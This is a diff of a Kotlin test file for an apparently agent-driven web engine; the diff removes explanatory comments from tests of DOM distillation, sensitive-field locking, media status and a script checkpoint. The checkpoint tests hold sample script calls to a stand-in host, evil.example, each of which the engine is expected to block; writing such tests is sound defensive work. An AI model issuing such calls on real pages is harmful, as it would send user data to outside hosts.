@@ -7,7 +7,6 @@ import org.junit.Assert.assertNull
 import org.junit.Assert.assertTrue
 import org.junit.Test
 
-/** Engine duyệt web (11/12/2026): logic thuần, test được trên JVM, không cần Android. */
 class WebEngineTest {
 
     private fun el(
@@ -26,21 +25,15 @@ class WebEngineTest {
         valuePresent = valuePresent,
     )
 
-    // ---------- Distiller JS: hình dạng + nhánh bắt buộc ----------
-
     @Test
     fun distillerStripsScriptsStylesSvgAndHidden() {
         val js = WebDomDistiller.DISTILLER_JS
-        // Lược bỏ script/style/SVG/noscript/template + phần tử ẩn.
         assertTrue(js.contains("script,style,svg,noscript,template"))
         assertTrue(js.contains("display === 'none'"))
         assertTrue(js.contains("visibility === 'hidden'"))
-        // Ngoài viewport cũng bỏ.
         assertTrue(js.contains("window.innerHeight"))
         assertTrue(js.contains("window.innerWidth"))
-        // Trả JSON chuỗi để evaluateJavascript đọc được.
         assertTrue(js.contains("JSON.stringify"))
-        // Nhỏ hơn giới hạn aapt2 rất nhiều (không phải string resource).
         assertTrue(js.length < 32_767)
     }
 
@@ -51,13 +44,9 @@ class WebEngineTest {
         assertTrue(js.contains("current-password"))
         assertTrue(js.contains("new-password"))
         assertTrue(js.contains("one-time-code"))
-        // Any cc-* autocomplete (cc-number, cc-exp, cc-csc, ...)
-        // marks the field payment.
         assertTrue(js.contains("indexOf('cc-') === 0"))
         assertTrue(js.contains("return 'payment'"))
-        // Fallback name/id chứa "password".
         assertTrue(js.contains("password"))
-        // Chỉ báo có giá trị, không bao giờ đưa value ra ngoài.
         assertTrue(js.contains("valuePresent"))
         assertFalse(js.contains("el.value,"))
         assertFalse(js.contains("value: el.value"))
@@ -96,7 +85,6 @@ class WebEngineTest {
         assertEquals("Search", parsed.elements[0].label)
         assertEquals(10, parsed.elements[0].bounds.x)
 
-        // evaluateJavascript bọc JSON trong chuỗi đã encode một lớp.
         val wrapped = WebDomDistiller.parse(
             "\"{\\\"elements\\\":[]}\"",
         )
@@ -107,14 +95,11 @@ class WebEngineTest {
         assertTrue(WebDomDistiller.parse("not json at all").elements.isEmpty())
     }
 
-    // ---------- C3: media state in the snapshot ----------
-
     @Test
     fun mediaBucketSecondsRoundsCoarselyAndDropsNonFinite() {
         assertEquals(80, mediaBucketSeconds(83.7))
         assertEquals(80, mediaBucketSeconds(89.9))
         assertEquals(0, mediaBucketSeconds(0.0))
-        // Live streams: duration is Infinity, unknown is NaN — both null.
         assertNull(mediaBucketSeconds(Double.POSITIVE_INFINITY))
         assertNull(mediaBucketSeconds(Double.NaN))
         assertNull(mediaBucketSeconds(null))
@@ -133,7 +118,6 @@ class WebEngineTest {
             "- video \"lofi radio\" [ref=4] [paused 1:20 / 3:40]",
             SnapshotBuilder.renderLine(4, paused),
         )
-        // Live stream: no duration, state still answers playing/paused.
         val live = DistilledElement(
             selector = "audio", role = "audio", label = "", type = "audio",
             mediaState = "playing", mediaTimeSec = 600, mediaDurationSec = null,
@@ -149,7 +133,6 @@ class WebEngineTest {
             mediaState = "paused", mediaTimeSec = 0, mediaDurationSec = 220,
         )
         assertEquals(1, refs.snapshot(listOf(paused))[0].ref)
-        // State and time are not part of the ref key.
         val playing = paused.copy(mediaState = "playing", mediaTimeSec = 30)
         assertEquals(1, refs.snapshot(listOf(playing))[0].ref)
         assertEquals("playing", refs.resolve(1)?.mediaState)
@@ -169,21 +152,17 @@ class WebEngineTest {
         assertNull(parsed.elements[0].mediaDurationSec)
     }
 
-    // ---------- RefMap: ổn định, stale, reset ----------
-
     @Test
     fun refAssignmentIsStableWithinPageState() {
         val refs = RefMap()
         val first = refs.snapshot(listOf(el("a", label = "Home"), el("b", label = "Search")))
         assertEquals(listOf(1, 2), first.map { it.ref })
 
-        // Snapshot sau: phần tử cũ giữ ref, phần tử mới nhận ref tiếp theo.
         val second = refs.snapshot(
             listOf(el("a", label = "Home"), el("b", label = "Search"), el("c", label = "Login")),
         )
         assertEquals(listOf(1, 2, 3), second.map { it.ref })
 
-        // Thứ tự đổi cũng không renumber.
         val third = refs.snapshot(listOf(el("c", label = "Login"), el("a", label = "Home")))
         assertEquals(listOf(3, 1), third.map { it.ref })
     }
@@ -215,8 +194,6 @@ class WebEngineTest {
         val after = refs.snapshot(listOf(el("x", label = "Other page")))
         assertEquals(1, after[0].ref)
     }
-
-    // ---------- SnapshotBuilder: cap, truncation, khóa ----------
 
     @Test
     fun snapshotRendersPlaywrightStyleLinesWithIndent() {
@@ -256,7 +233,7 @@ class WebEngineTest {
                 el(
                     "p", role = "textbox", label = "Password", type = "password",
                     isPassword = true, isLocked = true, sensitiveKind = "password",
-                    valuePresent = true, // dù trang đã có giá trị, snapshot cũng không lộ
+                    valuePresent = true,
                 ),
                 el(
                     "o", role = "textbox", label = "Code", type = "text",
@@ -272,7 +249,6 @@ class WebEngineTest {
         assertTrue(snap.contains("""- textbox "Password" [ref=1] [locked]"""))
         assertTrue(snap.contains("""- textbox "One-time code" [ref=2] [locked]"""))
         assertTrue(snap.contains("""- textbox "Payment" [ref=3] [locked]"""))
-        // Không có giá trị nào lọt vào snapshot.
         assertFalse(snap.contains("hunter2"))
         assertFalse(snap.contains("valuePresent"))
     }
@@ -291,8 +267,6 @@ class WebEngineTest {
         assertTrue(snap.contains("""- textbox "Name" [ref=2]"""))
         assertFalse(snap.contains("value"))
     }
-
-    // ---------- ScriptCheckpoint ----------
 
     private fun assertBlocked(code: String, origin: String = "https://example.com") {
         val result = ScriptCheckpoint.check(code, origin)
@@ -341,7 +315,6 @@ class WebEngineTest {
         assertBlocked(
             """var x = new XMLHttpRequest(); x.open('GET', 'https://evil.example/data');""",
         )
-        // URL viết bằng biến — không xác minh được đích nên cũng chặn.
         assertBlocked("""fetch(someUrl)""")
         assertBlocked("""fetch('https://' + host + '/x')""")
     }
@@ -373,7 +346,6 @@ class WebEngineTest {
 
     @Test
     fun checkpointRejectsMixedLiteralAndVariableNetworkCalls() {
-        // One good literal call must not cover a second unverifiable one.
         assertBlocked("fetch('/api/ok'); fetch(someUrl)")
         assertBlocked("fetch('/api/ok'); fetch(`https://evil.example/${'$'}{x}`)")
         assertBlocked("fetch(`/${'$'}{path}`)")
@@ -399,8 +371,6 @@ class WebEngineTest {
         assertAllowed("""window.scrollTo(0, 500)""")
     }
 
-    // ---------- InterpreterContextBuilder: mid-level, không full map ----------
-
     @Test
     fun interpreterContextExcludesFullMapAndIncludesLockedRefs() {
         val fullMap = (1..50).map { RefEntry(it, el("e$it", label = "Element $it")) }
@@ -417,7 +387,6 @@ class WebEngineTest {
             pageTitle = "Quotes",
         )
         val rendered = ctx.render()
-        // Chỉ có ref được chạm tới + ref khóa — không có toàn bộ map 50 ref.
         assertTrue(rendered.contains("[ref=3]"))
         assertTrue(rendered.contains("[ref=7]"))
         assertTrue(rendered.contains("Locked fields on this page"))
@@ -428,12 +397,9 @@ class WebEngineTest {
                 assertFalse("full map leaked ref ${entry.ref}", rendered.contains("Element ${entry.ref}"))
             }
         }
-        // System prompt cố định: giải thích tiếng thường, verdict clean/flagged.
         assertTrue(InterpreterContextBuilder.SYSTEM_PROMPT.contains("plain language"))
         assertTrue(InterpreterContextBuilder.SYSTEM_PROMPT.contains("flagged"))
     }
-
-    // ---------- Settle/snapshot wave (12/12/2026): state line, two tiers, merge ----------
 
     @Test
     fun stateLineSaysLoadedVisibleAndCounts() {
@@ -469,8 +435,6 @@ class WebEngineTest {
 
     @Test
     fun belowFoldMergeOneRefPerCardWithSemanticLabel() {
-        // One YouTube-style card: duration link, channel link, title
-        // link, action menu — four raw refs must become one choice.
         val heading = "Nhạc Chill Quán Cafe"
         val candidates = listOf(
             BelowCandidate("a:nth-of-type(1)", "link", "1:30:48", "div.card1", heading, listOf("1:30:48", "Phố Chill", "2.4M views")),
@@ -482,7 +446,6 @@ class WebEngineTest {
         val (items, total) = BelowFoldMerger.mergeWithTotal(candidates)
         assertEquals(2, total)
         assertEquals(2, items.size)
-        // Main ref points at the title link, label carries the meaning.
         assertEquals("a:nth-of-type(3)", items[0].selector)
         assertEquals("Nhạc Chill Quán Cafe · 1:30:48 · Phố Chill · 2.4M views", items[0].label)
         assertTrue(items[0].compact)
@@ -514,7 +477,6 @@ class WebEngineTest {
         assertTrue(snap.contains("Below (compact, click ref to open):"))
         assertTrue(snap.contains("- [ref=5] Video A · 1:00"))
         assertTrue(snap.contains("+18 more below"))
-        // No below items: old single-tier format, no headers.
         val plain = SnapshotBuilder.build("https://example.com", "Example", inView)
         assertFalse(plain.contains("In view:"))
         assertFalse(plain.contains("Below"))
@@ -549,8 +511,6 @@ class WebEngineTest {
         assertTrue(FindMatcher.isActionable(entries[0].element))
         assertFalse(FindMatcher.isActionable(entries[1].element))
     }
-
-    // ---------- Media status line (12/12/2026) ----------
 
     private fun mediaPage(
         paused: Boolean = true,
@@ -606,30 +566,21 @@ class WebEngineTest {
 
     @Test
     fun mediaLineReportsUnavailableInsteadOfSilence() {
-        // The real-device case: copyright-blocked live recording,
-        // correct URL and title, no audio, agent reported success.
         assertEquals(
             "media: unavailable, the page reports this video cannot be played",
             MediaStatusLine.line(
                 mediaPage(unavailableText = true, readyState = 0, duration = null, time = 0),
             ),
         )
-        // Unavailable text with no media element at all still reports.
-        // No player on the page: no media line, even if the text
-        // mentions unavailable video (news pages stay clean).
         assertEquals(null, MediaStatusLine.line(mediaPage(present = false, unavailableText = true)))
     }
 
     @Test
     fun mediaLineReportsErrorAndNoSource() {
-        // A real MEDIA_ERR_SRC_NOT_SUPPORTED is an error, worded as
-        // the player's report, not a stream verdict.
         assertEquals(
             "media: error, the player reports no playable source",
             MediaStatusLine.line(mediaPage(errorCode = 4)),
         )
-        // NO_SOURCE / no source connected is a lazy player awaiting
-        // its trigger: not initialized, never an error headline.
         val idle = MediaStatusLine.line(mediaPage(networkState = 3))!!
         assertTrue(idle.startsWith("media: not initialized yet"))
         assertFalse(idle.contains("error"))
@@ -728,7 +679,6 @@ class WebEngineTest {
         )
         assertTrue(link.contains("[href=https://example.com/beta]"))
         assertTrue(link.contains("[disabled]"))
-        // Locked fields never show a value.
         val locked = SnapshotBuilder.renderLine(
             10,
             DistilledElement(
